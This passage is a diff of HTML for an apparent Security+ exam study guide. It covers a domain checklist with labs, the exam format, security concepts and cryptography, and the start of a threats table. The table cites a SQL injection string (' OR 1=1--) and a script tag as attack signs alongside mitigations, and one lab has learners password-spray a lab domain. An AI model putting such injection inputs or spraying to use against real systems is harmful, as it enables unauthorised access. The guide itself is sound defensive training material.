+<li><label><input type="checkbox" data-k="7.3"><span><b>Network attacks</b> &mdash; DDoS (amplified, reflected), DNS attacks, wireless, on-path, credential replay</span></label></li>
+<li><label><input type="checkbox" data-k="7.4"><span><b>Application attacks</b> &mdash; injection, buffer overflow, replay, privilege escalation, forgery, directory traversal</span></label></li>
+<li><label><input type="checkbox" data-k="7.5"><span><b>Crypto and password attacks</b> &mdash; downgrade, collision, birthday, spraying, brute force</span></label></li>
+<li><label><input type="checkbox" data-k="7.6"><span><b>Indicators</b> &mdash; account lockout, concurrent sessions, impossible travel, resource consumption, missing logs</span></label></li>
+<li><label><input type="checkbox" data-k="7.7"><span><b>Mitigations</b> &mdash; segmentation, access control, allow lists, isolation, patching, encryption, monitoring, least privilege, hardening</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Read five log excerpts and name the attack in each.</p>
+<p class="lab"><b>Hands-on</b>Run a password spray against a lab domain and find it in the event logs.</p>
+</li>
+<li class="toc-part lv-Core" id="part-8">
+<div class="top"><span class="pn">Part 8</span><span class="lvn">Core</span><span class="tag">Domain 3</span><span class="cnt">0/7</span></div>
+<h3>Architecture models and infrastructure</h3>
+<p class="why">Different architectures bring different risks.</p>
+<div class="inbook">In this book <a href="#arch" data-goto="arch">Ch 6 &middot; Security Architecture</a><a href="#arch-dd" data-goto="arch-dd">Ch 7 &middot; Deep Dive: Architecture</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="8.1"><span><b>Models</b> &mdash; cloud (responsibility matrix, hybrid, third-party), IaC, serverless, microservices</span></label></li>
+<li><label><input type="checkbox" data-k="8.2"><span><b>Network models</b> &mdash; physical isolation (air gap), logical segmentation, SDN</span></label></li>
+<li><label><input type="checkbox" data-k="8.3"><span><b>Special systems</b> &mdash; on-premises, centralised vs decentralised, containers, virtualisation, IoT, ICS/SCADA, RTOS, embedded</span></label></li>
+<li><label><input type="checkbox" data-k="8.4"><span><b>Considerations</b> &mdash; availability, resilience, cost, responsiveness, scalability, patching, power, compute</span></label></li>
+<li><label><input type="checkbox" data-k="8.5"><span><b>Infrastructure</b> &mdash; device placement, zones, attack surface, connectivity, fail modes</span></label></li>
+<li><label><input type="checkbox" data-k="8.6"><span><b>Appliances</b> &mdash; jump server, proxy, IPS/IDS, load balancer, sensors, firewalls (WAF, UTM, NGFW, L4/L7)</span></label></li>
+<li><label><input type="checkbox" data-k="8.7"><span><b>Secure communication</b> &mdash; VPN, remote access, tunnelling (TLS, IPsec), SD-WAN, SASE</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Place a WAF, IPS, jump server and VPN gateway correctly on a network diagram.</p>
+<p class="lab"><b>Hands-on</b>Draw your organisation's network (or a lab) into zones and mark every trust boundary.</p>
+</li>
+<li class="toc-part lv-Core" id="part-9">
+<div class="top"><span class="pn">Part 9</span><span class="lvn">Core</span><span class="tag">Domain 3</span><span class="cnt">0/9</span></div>
+<h3>Data protection and resilience</h3>
+<p class="why">Data is what attackers want; resilience is what keeps the business running.</p>
+<div class="inbook">In this book <a href="#arch" data-goto="arch">Ch 6 &middot; Security Architecture</a><a href="#arch-dd" data-goto="arch-dd">Ch 7 &middot; Deep Dive: Architecture</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="9.1"><span><b>Data types and classification</b> &mdash; regulated, trade secret, IP, legal, financial; public, private, sensitive, confidential, restricted, critical</span></label></li>
+<li><label><input type="checkbox" data-k="9.2"><span><b>Data states</b> &mdash; at rest, in transit, in use</span></label></li>
+<li><label><input type="checkbox" data-k="9.3"><span><b>Considerations</b> &mdash; data sovereignty, geolocation</span></label></li>
+<li><label><input type="checkbox" data-k="9.4"><span><b>Protection methods</b> &mdash; geographic restrictions, encryption, hashing, masking, tokenisation, obfuscation, segmentation, permission restrictions</span></label></li>
+<li><label><input type="checkbox" data-k="9.5"><span><b>High availability</b> &mdash; load balancing vs clustering</span></label></li>
+<li><label><input type="checkbox" data-k="9.6"><span><b>Site considerations</b> &mdash; hot, cold, warm, geographic dispersion</span></label></li>
+<li><label><input type="checkbox" data-k="9.7"><span><b>Platform diversity, multi-cloud and capacity planning</b> &mdash; people, technology, infrastructure</span></label></li>
+<li><label><input type="checkbox" data-k="9.8"><span><b>Testing</b> &mdash; tabletop, failover, simulation, parallel processing</span></label></li>
+<li><label><input type="checkbox" data-k="9.9"><span><b>Backups and power</b> &mdash; onsite/offsite, frequency, encryption, snapshots, replication, journaling; UPS and generators</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Choose a backup and site strategy for a given RPO and RTO.</p>
+<p class="lab"><b>Hands-on</b>Back up a VM, restore it to a new host and time how long it takes.</p>
+</li>
+<li class="toc-part lv-Core" id="part-10">
+<div class="top"><span class="pn">Part 10</span><span class="lvn">Core</span><span class="tag">Domain 4</span><span class="cnt">0/6</span></div>
+<h3>Hardening and asset management</h3>
+<p class="why">Secure baselines stop most attacks before they start.</p>
+<div class="inbook">In this book <a href="#ops" data-goto="ops">Ch 8 &middot; Security Operations</a><a href="#ops-dd" data-goto="ops-dd">Ch 9 &middot; Deep Dive: Operations I</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="10.1"><span><b>Secure baselines</b> &mdash; establish, deploy, maintain (CIS benchmarks)</span></label></li>
+<li><label><input type="checkbox" data-k="10.2"><span><b>Hardening targets</b> &mdash; mobile, workstations, switches, routers, cloud, servers, ICS, embedded, IoT</span></label></li>
+<li><label><input type="checkbox" data-k="10.3"><span><b>Wireless</b> &mdash; site surveys, heat maps, WPA3, RADIUS/802.1X</span></label></li>
+<li><label><input type="checkbox" data-k="10.4"><span><b>Mobile solutions</b> &mdash; MDM, BYOD, COPE, CYOD; connection methods</span></label></li>
+<li><label><input type="checkbox" data-k="10.5"><span><b>Application security</b> &mdash; input validation, secure cookies, static analysis, code signing, sandboxing</span></label></li>
+<li><label><input type="checkbox" data-k="10.6"><span><b>Asset management</b> &mdash; acquisition, assignment, inventory, disposal (sanitisation, destruction, certification, retention)</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Write a hardening checklist for a new Linux web server.</p>
+<p class="lab"><b>Hands-on</b>Run a CIS benchmark scan (e.g. with Lynis or CIS-CAT Lite) and fix three findings.</p>
+</li>
+<li class="toc-part lv-Core" id="part-11">
+<div class="top"><span class="pn">Part 11</span><span class="lvn">Core</span><span class="tag">Domain 4</span><span class="cnt">0/5</span></div>
+<h3>Vulnerability management and monitoring</h3>
+<p class="why">Finding weaknesses and watching for attacks is daily security operations work.</p>
+<div class="inbook">In this book <a href="#ops" data-goto="ops">Ch 8 &middot; Security Operations</a><a href="#ops-dd" data-goto="ops-dd">Ch 9 &middot; Deep Dive: Operations I</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="11.1"><span><b>Identification</b> &mdash; scanning, application analysis, threat feeds (OSINT, ISACs, dark web), pen testing, bug bounty, audits</span></label></li>
+<li><label><input type="checkbox" data-k="11.2"><span><b>Analysis</b> &mdash; confirmation, false positives/negatives, prioritisation, CVSS, CVE, classification, exposure, environment, risk tolerance</span></label></li>
+<li><label><input type="checkbox" data-k="11.3"><span><b>Response</b> &mdash; patching, insurance, segmentation, compensating controls, exceptions; validation (rescan, audit, verify); reporting</span></label></li>
+<li><label><input type="checkbox" data-k="11.4"><span><b>Monitoring</b> &mdash; systems, applications, infrastructure; log aggregation, alerting, scanning, reporting, archiving, quarantine, tuning</span></label></li>
+<li><label><input type="checkbox" data-k="11.5"><span><b>Tools</b> &mdash; SCAP, benchmarks, agents, SIEM, antivirus, DLP, SNMP traps, NetFlow, vulnerability scanners</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Given a scan report, prioritise five findings using CVSS and asset exposure.</p>
+<p class="lab"><b>Hands-on</b>Scan a lab VM with OpenVAS, patch the top finding, and rescan to validate.</p>
+</li>
+<li class="toc-part lv-Core" id="part-12">
+<div class="top"><span class="pn">Part 12</span><span class="lvn">Core</span><span class="tag">Domain 4</span><span class="cnt">0/7</span></div>
+<h3>Identity, access and automation</h3>
+<p class="why">Identity is the new perimeter.</p>
+<div class="inbook">In this book <a href="#ops" data-goto="ops">Ch 8 &middot; Security Operations</a><a href="#ops-dd2" data-goto="ops-dd2">Ch 10 &middot; Deep Dive: Operations II</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="12.1"><span><b>Enterprise capabilities</b> &mdash; firewall rules, IDS/IPS signatures, web filtering, OS security (Group Policy, SELinux), secure protocols, DNS filtering, email security (DMARC, DKIM, SPF), FIM, DLP, NAC, EDR/XDR, user behaviour analytics</span></label></li>
+<li><label><input type="checkbox" data-k="12.2"><span><b>Identity lifecycle</b> &mdash; provisioning and de-provisioning, permission assignments, identity proofing</span></label></li>
+<li><label><input type="checkbox" data-k="12.3"><span><b>Federation and SSO</b> &mdash; LDAP, OAuth, SAML, interoperability, attestation</span></label></li>
+<li><label><input type="checkbox" data-k="12.4"><span><b>Access models</b> &mdash; MAC, DAC, RBAC, rule-based, ABAC, time-of-day, least privilege</span></label></li>
+<li><label><input type="checkbox" data-k="12.5"><span><b>MFA</b> &mdash; implementations, biometrics, hard/soft tokens, security keys; something you know, have, are, somewhere you are</span></label></li>
+<li><label><input type="checkbox" data-k="12.6"><span><b>Passwords and PAM</b> &mdash; length, complexity, reuse, managers, passwordless; just-in-time, vaulting, ephemeral credentials</span></label></li>
+<li><label><input type="checkbox" data-k="12.7"><span><b>Automation</b> &mdash; provisioning, guardrails, security groups, ticketing, escalation, CI testing, APIs; benefits and risks</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Choose the access control model for five scenarios.</p>
+<p class="lab"><b>Hands-on</b>Set up MFA and SSO for a lab app with an identity provider such as Keycloak.</p>
+</li>
+<li class="toc-part lv-Core" id="part-13">
+<div class="top"><span class="pn">Part 13</span><span class="lvn">Core</span><span class="tag">Domain 4</span><span class="cnt">0/5</span></div>
+<h3>Incident response and forensics</h3>
+<p class="why">When prevention fails, a practised response limits the damage.</p>
+<div class="inbook">In this book <a href="#ops" data-goto="ops">Ch 8 &middot; Security Operations</a><a href="#ops-dd2" data-goto="ops-dd2">Ch 10 &middot; Deep Dive: Operations II</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="13.1"><span><b>Process</b> &mdash; preparation, detection, analysis, containment, eradication, recovery, lessons learned</span></label></li>
+<li><label><input type="checkbox" data-k="13.2"><span><b>Training and testing</b> &mdash; tabletop exercises, simulations</span></label></li>
+<li><label><input type="checkbox" data-k="13.3"><span><b>Root cause analysis and threat hunting</b> &mdash; proactive searching</span></label></li>
+<li><label><input type="checkbox" data-k="13.4"><span><b>Digital forensics</b> &mdash; legal hold, chain of custody, acquisition, reporting, preservation, e-discovery</span></label></li>
+<li><label><input type="checkbox" data-k="13.5"><span><b>Investigation data sources</b> &mdash; firewall, application, endpoint, OS, IPS/IDS, network logs, metadata; vulnerability scans, dashboards, packet captures</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Walk through a ransomware incident step by step, naming the IR phase of each action.</p>
+<p class="lab"><b>Hands-on</b>Run a tabletop exercise for a phishing-led account compromise with two friends or colleagues.</p>
+</li>
+<li class="toc-part lv-Core" id="part-14">
+<div class="top"><span class="pn">Part 14</span><span class="lvn">Core</span><span class="tag">Domain 5</span><span class="cnt">0/7</span></div>
+<h3>Governance, risk and compliance</h3>
+<p class="why">Security programmes must be governed, measured and audited.</p>
+<div class="inbook">In this book <a href="#program" data-goto="program">Ch 11 &middot; Programme Management &amp; Oversight</a><a href="#program-dd" data-goto="program-dd">Ch 12 &middot; Deep Dive: Governance &amp; Risk</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="14.1"><span><b>Governance documents</b> &mdash; policies, standards, procedures, guidelines; external considerations (regulatory, legal, industry)</span></label></li>
+<li><label><input type="checkbox" data-k="14.2"><span><b>Governance structures</b> &mdash; boards, committees, government entities, centralised vs decentralised; roles (owner, controller, processor, custodian/steward)</span></label></li>
+<li><label><input type="checkbox" data-k="14.3"><span><b>Risk management</b> &mdash; identification, assessment (ad hoc, recurring, one-time, continuous), analysis (SLE, ALE, ARO, probability, impact), register, tolerance, appetite, strategies, reporting, BIA (RTO, RPO, MTTR, MTBF)</span></label></li>
+<li><label><input type="checkbox" data-k="14.4"><span><b>Third-party risk</b> &mdash; vendor assessment and selection, agreement types (SLA, MOA, MOU, MSA, WO/SOW, NDA, BPA), monitoring, questionnaires, rules of engagement</span></label></li>
+<li><label><input type="checkbox" data-k="14.5"><span><b>Compliance</b> &mdash; reporting, consequences, monitoring, privacy (legal implications, data subject, controller vs processor, right to be forgotten)</span></label></li>
+<li><label><input type="checkbox" data-k="14.6"><span><b>Audits and assessments</b> &mdash; attestation, internal and external, penetration testing types and environments</span></label></li>
+<li><label><input type="checkbox" data-k="14.7"><span><b>Security awareness</b> &mdash; phishing campaigns, anomalous behaviour, user guidance, reporting and monitoring, development and execution</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Calculate SLE and ALE for three scenarios and choose a treatment for each.</p>
+<p class="lab"><b>Hands-on</b>Build a five-row risk register for a small business with owners and treatments.</p>
+</li>
+<li class="toc-part lv-Mastery" id="part-15">
+<div class="top"><span class="pn">Part 15</span><span class="lvn">Mastery</span><span class="tag">Final stage</span><span class="cnt">0/5</span></div>
+<h3>Exam readiness</h3>
+<p class="why">Technique and pacing turn knowledge into a passing score.</p>
+<div class="inbook">In this book <a href="#quiz" data-goto="quiz">Ch 13 &middot; Practice Questions</a><a href="#quiz2" data-goto="quiz2">Ch 14 &middot; Practice Set 2</a><a href="#cheat" data-goto="cheat">Ch 15 &middot; Cheat Sheet</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="15.1"><span><b>PBQ strategy</b> &mdash; flag and skip, return with time saved</span></label></li>
+<li><label><input type="checkbox" data-k="15.2"><span><b>Qualifiers</b> &mdash; BEST, FIRST, MOST, LEAST</span></label></li>
+<li><label><input type="checkbox" data-k="15.3"><span><b>Acronym fluency</b> &mdash; the full acronym list from the objectives</span></label></li>
+<li><label><input type="checkbox" data-k="15.4"><span><b>Practice tests</b> &mdash; timed, with review of every wrong answer</span></label></li>
+<li><label><input type="checkbox" data-k="15.5"><span><b>Weak-domain loop</b> &mdash; re-study anything under 80%</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Score 85% or more on two full practice exams from different providers.</p>
+<p class="lab"><b>Hands-on</b>Do 20 PBQ-style drills: log analysis, firewall rules, control matching, attack identification.</p>
+</li>
+</ol>
+<div class="toc-foot">
+<div><b class="h">Capstone: prove you've mastered it</b><p>Secure a small company end to end: classify its data, design a segmented network with a DMZ and VPN, harden its servers to CIS baselines, deploy MFA with SSO, run and act on a vulnerability scan, set up a SIEM with three tuned alerts, write an incident response plan and test it with a tabletop, and present a risk register with ALE calculations.</p></div>
+<div><b class="h">Where to go next in the library</b><ul><li><a href="The%20CySA+%20Picture%20Book.html">The CySA+ Picture Book</a></li><li><a href="The%20CISSP%20Picture%20Book.html">The CISSP Picture Book</a></li><li><a href="The%20Cybersecurity%20Picture%20Book.html">The Cybersecurity Picture Book</a></li><li><a href="The%20Cryptography%20Picture%20Book.html">The Cryptography Picture Book</a></li></ul></div>
+</div></div></section>
+<!-- TOC:END -->
+
+
+<!-- EXAM -->
+<section class="spread" id="exam" data-name="The Exam">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="Domain weights for SY0-701 and SY0-801 as two stacked bars">
+      <text x="240" y="30" text-anchor="middle" class="lbl">SY0-701 (retiring Jun 2027)</text>
+      <rect x="20" y="44" width="53" height="44" class="k fc"/><rect x="73" y="44" width="97" height="44" class="k fr"/><rect x="170" y="44" width="79" height="44" class="k fg"/><rect x="249" y="44" width="123" height="44" class="k fm"/><rect x="372" y="44" width="88" height="44" class="k fv"/>
+      <text x="46" y="71" text-anchor="middle" class="sm on" style="fill:var(--leaf)">12</text><text x="121" y="71" text-anchor="middle" class="sm on" style="fill:var(--leaf)">Threats 22</text><text x="209" y="71" text-anchor="middle" class="sm on" style="fill:var(--leaf)">Arch 18</text><text x="310" y="71" text-anchor="middle" class="sm">Operations 28</text><text x="416" y="71" text-anchor="middle" class="sm on" style="fill:var(--leaf)">Prog 20</text>
+      <text x="240" y="150" text-anchor="middle" class="lbl">SY0-801 (from ~17 Nov 2026)</text>
+      <rect x="20" y="164" width="70" height="44" class="k fc"/><rect x="90" y="164" width="106" height="44" class="k fr"/><rect x="196" y="164" width="84" height="44" class="k fg"/><rect x="280" y="164" width="118" height="44" class="k fm"/><rect x="398" y="164" width="62" height="44" class="k fv"/>
+      <text x="55" y="191" text-anchor="middle" class="sm on" style="fill:var(--leaf)">16</text><text x="143" y="191" text-anchor="middle" class="sm on" style="fill:var(--leaf)">Threats 24</text><text x="238" y="191" text-anchor="middle" class="sm on" style="fill:var(--leaf)">Arch 19</text><text x="339" y="191" text-anchor="middle" class="sm">Operations 27</text><text x="429" y="191" text-anchor="middle" class="sm on" style="fill:var(--leaf)">14</text>
+      <rect x="20" y="238" width="440" height="118" rx="8" class="k fpa"/>
+      <text x="36" y="262" class="lbl">Both versions</text>
+      <text x="36" y="286" class="sm">max 90 questions · 90 minutes · pass 750 on 100–900</text>
+      <text x="36" y="306" class="sm">multiple choice + performance-based questions (PBQs)</text>
+      <text x="36" y="326" class="sm">Operations is the biggest domain in each</text>
+      <text x="36" y="346" class="sm">valid 3 years · renew with 50 CEUs</text>
+    </svg>
+    <div class="caption">PLATE 1 — Operations and threats make up about half of either exam.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 1 · The exam</div>
+    <h2>Format and blueprint</h2>
+    <div class="tbl"><table>
+      <tr><th>Domain</th><th>SY0-701</th><th>SY0-801</th></tr>
+      <tr><td>General security concepts</td><td>12%</td><td>16%</td></tr>
+      <tr><td>Threats, vulnerabilities &amp; mitigations / attacks</td><td>22%</td><td>24%</td></tr>
+      <tr><td>Security architecture</td><td>18%</td><td>19%</td></tr>
+      <tr><td>Security operations</td><td>28%</td><td>27%</td></tr>
+      <tr><td>Security programme management &amp; oversight</td><td>20%</td><td>14%</td></tr>
+    </table></div>
+    <div class="dom">
+      <div><span>Operations (801)<i style="width:100%;background:var(--marigold)"></i></span><span class="w">27%</span></div>
+      <div><span>Threats (801)<i style="width:89%;background:var(--coral)"></i></span><span class="w">24%</span></div>
+      <div><span>Architecture (801)<i style="width:70%;background:var(--mint)"></i></span><span class="w">19%</span></div>
+      <div><span>Concepts (801)<i style="width:59%"></i></span><span class="w">16%</span></div>
+      <div><span>Programme mgmt (801)<i style="width:52%;background:var(--plum)"></i></span><span class="w">14%</span></div>
+    </div>
+    <div class="trap"><b>Exam trap</b><p>PBQs usually come first and take the longest. Flag them, answer the multiple-choice questions, then come back with the time you saved.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"I'm studying for 801, but 701 material covers most of it. I'll add the newer AI and cloud topics."</p></div>
+  </div>
+</section>
+
+<!-- CONCEPTS -->
+<section class="spread" id="concepts" data-name="General Security Concepts">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="CIA triad triangle; AAA steps; zero trust control plane with policy engine and policy enforcement point; control categories and types grid">
+      <path d="M120 40 L210 190 H30 Z" class="k fpa"/>
+      <text x="120" y="34" text-anchor="middle" class="lbl">Confidentiality</text>
+      <text x="22" y="210" class="lbl">Integrity</text><text x="218" y="210" text-anchor="end" class="lbl">Availability</text>
+      <text x="120" y="150" text-anchor="middle" class="sm">CIA triad</text>
+      <text x="120" y="168" text-anchor="middle" class="sm">+ non-repudiation</text>
+      <rect x="260" y="30" width="200" height="34" rx="6" class="k fc"/><text x="360" y="52" text-anchor="middle" class="sm on" style="fill:var(--leaf)">Identify → Authenticate</text>
+      <rect x="260" y="70" width="200" height="34" rx="6" class="k fg"/><text x="360" y="92" text-anchor="middle" class="sm on" style="fill:var(--leaf)">Authorise</text>
+      <rect x="260" y="110" width="200" height="34" rx="6" class="k fv"/><text x="360" y="132" text-anchor="middle" class="sm on" style="fill:var(--leaf)">Account (audit trail)</text>
+      <rect x="260" y="156" width="200" height="56" rx="6" class="k fm"/><text x="360" y="178" text-anchor="middle" class="sm">Zero trust: PE + PA decide,</text><text x="360" y="198" text-anchor="middle" class="sm">PEP enforces every request</text>
+      <rect x="20" y="236" width="440" height="120" rx="8" class="k s1"/>
+      <text x="36" y="258" class="lbl">Control categories × types</text>
+      <text x="36" y="282" class="sm">technical · managerial · operational · physical</text>
+      <text x="36" y="304" class="sm">preventive · deterrent · detective · corrective</text>
+      <text x="36" y="324" class="sm">compensating · directive</text>
+      <text x="36" y="346" class="sm">e.g. a firewall rule = technical + preventive</text>
+    </svg>
+    <div class="caption">PLATE 2 — Every control has a category (what it is) and a type (what it does).</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 2 · Domain 1 · 12% → 16%</div>
+    <h2>General security concepts</h2>
+    <dl class="terms">
+      <dt>CIA</dt><dd>confidentiality (encryption, access control), integrity (hashing, signatures), availability (redundancy, backups)</dd>
+      <dt>AAA</dt><dd>authentication, authorisation, accounting; for people <i>and</i> systems (certificates, service accounts)</dd>
+      <dt>zero trust</dt><dd>never trust, always verify; control plane (policy engine and administrator) and data plane (PEP); adaptive identity, implicit trust zones</dd>
+      <dt>gap analysis</dt><dd>compare the current state with the target framework</dd>
+      <dt>change management</dt><dd>approval, owners, impact analysis, test results, backout plan, maintenance windows</dd>
+      <dt>deception</dt><dd>honeypots, honeynets, honeyfiles, honeytokens</dd>
+      <dt>physical</dt><dd>bollards, access vestibules (mantraps), guards, badges, sensors</dd>
+    </dl>
+    <p>Crypto basics are in this domain too: symmetric vs asymmetric encryption, hashing and salting, digital signatures, PKI and certificates, key escrow, HSM and TPM, blockchain. See The Cryptography Picture Book.</p>
+    <div class="trap"><b>Exam trap</b><p>Hashing gives <b>integrity</b>, not confidentiality. A digital signature (hash encrypted with the sender's private key) gives integrity, authentication and <b>non-repudiation</b>.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"The CCTV is a physical detective control; the warning sign is a physical deterrent."</p></div>
+  </div>
+</section>
+
+<section class="spread wide" id="concepts-dd" data-name="Deep Dive: Concepts &amp; Crypto">
+  <div class="wide-in">
+    <div class="eyebrow">Chapter 3 · Domain 1 deep dive</div>
+    <h2>Controls, zero trust, change management and cryptography, in detail</h2>
+    <div class="deep">
+      <div class="cell">
+        <h3>1 · Classify controls by category and type</h3>
+        <div class="tbl"><table>
+          <tr><th>Example</th><th>Category</th><th>Type</th></tr>
+          <tr><td>Firewall rule</td><td>technical</td><td>preventive</td></tr>
+          <tr><td>Security policy</td><td>managerial</td><td>directive</td></tr>
+          <tr><td>Security awareness training</td><td>operational</td><td>preventive</td></tr>
+          <tr><td>CCTV camera</td><td>physical</td><td>detective (and deterrent)</td></tr>
+          <tr><td>"Beware of dog" sign</td><td>physical</td><td>deterrent</td></tr>
+          <tr><td>Restore from backup</td><td>technical</td><td>corrective</td></tr>
+          <tr><td>Manual review because the old system can't log</td><td>operational</td><td>compensating</td></tr>
+          <tr><td>SIEM alert</td><td>technical</td><td>detective</td></tr>
+        </table></div>
+      </div>
+      <div class="cell">
+        <h3>2 · Zero trust, piece by piece</h3>
+        <ul>
+          <li><b>Control plane</b>: <i>adaptive identity</i> (context such as location and device), <i>threat scope reduction</i>, <i>policy-driven access control</i>, the <b>policy engine</b> (decides) and <b>policy administrator</b> (tells the PEP).</li>
+          <li><b>Data plane</b>: the <i>subject/system</i> asking for access, the <b>policy enforcement point</b> (allows or blocks the session), and <i>implicit trust zones</i> (areas where trust is assumed, which zero trust shrinks).</li>
+          <li>Principles: verify explicitly, least privilege, assume breach, micro-segmentation.</li>
+        </ul>
+      </div>
+      <div class="cell">
+        <h3>3 · Change management</h3>
+        <ol>
+          <li>Request with an <b>owner</b> and stakeholders.</li>
+          <li><b>Impact analysis</b>, test results, <b>backout plan</b>.</li>
+          <li><b>Approval</b> (CAB), scheduled in a <b>maintenance window</b>.</li>
+          <li>Implement following the SOP; watch for service restarts, application restarts, downtime, legacy applications and dependencies.</li>
+          <li>Update diagrams, policies and procedures; keep everything under <b>version control</b>.</li>
+        </ol>
+        <p>Technical controls: allow/deny lists, restricted activities.</p>
+      </div>
+      <div class="cell">
+        <h3>4 · Algorithms at a glance</h3>
+        <div class="tbl"><table>
+          <tr><th>Purpose</th><th>Use</th><th>Avoid</th></tr>
+          <tr><td>Symmetric encryption</td><td>AES-256, ChaCha20</td><td>DES, 3DES, RC4</td></tr>
+          <tr><td>Asymmetric / key exchange</td><td>RSA 2048+, ECC, (EC)DHE</td><td>RSA 1024</td></tr>
+          <tr><td>Hashing</td><td>SHA-256, SHA-3</td><td>MD5, SHA-1</td></tr>
+          <tr><td>Password storage</td><td>bcrypt, PBKDF2, Argon2 + salt</td><td>plain or unsalted hashes</td></tr>
+          <tr><td>Message authentication</td><td>HMAC</td><td>hash without a key</td></tr>
+        </table></div>
+        <p>Symmetric is fast (bulk data); asymmetric solves key distribution and signatures. TLS uses both: asymmetric to agree a key, symmetric for the data. Ephemeral keys give <b>perfect forward secrecy</b>.</p>
+      </div>
+      <div class="cell">
+        <h3>5 · PKI and certificates</h3>
+        <ul>
+          <li>Chain: <b>root CA</b> (offline) → intermediate CA → leaf certificate.</li>
+          <li>Request: generate a key pair → <b>CSR</b> → CA signs → install.</li>
+          <li><b>Wildcard</b> <code>*.example.com</code> covers one level of subdomain; <b>SAN</b> lists several names in one cert.</li>
+          <li>Revocation: <b>CRL</b> (downloaded list) vs <b>OCSP</b> (live query); OCSP stapling lets the server attach the status.</li>
+          <li>Self-signed certificates are fine internally but aren't trusted by default.</li>
+          <li>Key protection: <b>TPM</b> (chip in the device, measured boot), <b>HSM</b> (dedicated appliance, high volume), <b>KMS</b> (cloud), <b>secure enclave</b> (isolated processor area); <b>key escrow</b> (third party holds a copy).</li>
+        </ul>
+      </div>
+      <div class="cell">
+        <h3>6 · Which key does what?</h3>
+        <div class="tbl"><table>
+          <tr><th>Goal</th><th>Sender uses</th><th>Receiver uses</th></tr>
+          <tr><td>Confidentiality</td><td>receiver's <b>public</b> key</td><td>own <b>private</b> key</td></tr>
+          <tr><td>Signature</td><td>own <b>private</b> key</td><td>sender's <b>public</b> key</td></tr>
+        </table></div>
+        <p>Obfuscation: <b>steganography</b> (hide data in images or audio), <b>tokenisation</b>, <b>data masking</b>. Blockchain is an open public ledger whose integrity comes from chained hashes.</p>
+      </div>
+    </div>
+    <div class="trap"><b>Exam trap</b><p>A <b>salt</b> defeats rainbow tables (precomputed hashes) because identical passwords get different hashes. <b>Key stretching</b> slows brute force. Questions often name one when they mean the other.</p></div>
+  </div>
+</section>
+
+
+<!-- THREATS -->
+<section class="spread" id="threats" data-name="Threats &amp; Attacks">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="Threat actors arranged by sophistication and resources; attack vectors; common attack indicators">
+      <text x="240" y="26" text-anchor="middle" class="lbl">Threat actors: resources and sophistication</text>
+      <path d="M40 160 H450 M40 160 V40" class="k nf"/>
+      <text x="245" y="178" text-anchor="middle" class="sm">resources / funding →</text>
+      <circle cx="80" cy="140" r="20" class="k s1"/><text x="80" y="144" text-anchor="middle" class="sm">unskilled</text>
+      <circle cx="160" cy="118" r="22" class="k fm"/><text x="160" y="122" text-anchor="middle" class="sm">hacktivist</text>
+      <circle cx="245" cy="110" r="22" class="k fv"/><text x="245" y="114" text-anchor="middle" class="sm on" style="fill:var(--leaf)">insider</text>
+      <circle cx="330" cy="82" r="26" class="k fr"/><text x="330" y="86" text-anchor="middle" class="sm on" style="fill:var(--leaf)">organised</text>
+      <circle cx="414" cy="58" r="28" class="k fc"/><text x="414" y="62" text-anchor="middle" class="sm on" style="fill:var(--leaf)">nation-state</text>
+      <rect x="20" y="198" width="210" height="158" rx="8" class="k fpa"/>
+      <text x="36" y="220" class="lbl">Vectors</text>
+      <text x="36" y="244" class="sm">phishing · vishing · smishing</text>
+      <text x="36" y="264" class="sm">BEC · watering hole · pretext</text>
+      <text x="36" y="284" class="sm">removable media · supply chain</text>
+      <text x="36" y="304" class="sm">unpatched / default creds</text>
+      <text x="36" y="324" class="sm">open ports · rogue Wi-Fi</text>
+      <text x="36" y="344" class="sm">deepfakes · prompt injection</text>
+      <rect x="250" y="198" width="210" height="158" rx="8" class="k s2"/>
+      <text x="266" y="220" class="lbl">Indicators</text>
+      <text x="266" y="244" class="sm">impossible travel</text>
+      <text x="266" y="264" class="sm">account lockouts</text>
+      <text x="266" y="284" class="sm">missing / altered logs</text>
+      <text x="266" y="304" class="sm">resource exhaustion</text>
+      <text x="266" y="324" class="sm">concurrent sessions</text>
+      <text x="266" y="344" class="sm">blocked content spikes</text>
+    </svg>
+    <div class="caption">PLATE 3 — Match the actor to its motive, the vector to its fix, and the indicator to the attack.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 4 · Domain 2 · 22% → 24%</div>
+    <h2>Threats, vulnerabilities and attacks</h2>
+    <div class="tbl"><table>
+      <tr><th>Attack</th><th>Tell-tale sign</th><th>Mitigation</th></tr>
+      <tr><td>SQL injection</td><td><code>' OR 1=1--</code> in input</td><td>parameterised queries, input validation, WAF</td></tr>
+      <tr><td>XSS</td><td><code>&lt;script&gt;</code> reflected or stored</td><td>output encoding, CSP</td></tr>
+      <tr><td>Buffer overflow</td><td>long input, NOP sled</td><td>bounds checking, ASLR, DEP</td></tr>
+      <tr><td>Ransomware</td><td>mass file renames, ransom note</td><td>offline backups, EDR, segmentation</td></tr>
+      <tr><td>Password spraying</td><td>one password, many accounts</td><td>MFA, lockout, monitoring</td></tr>
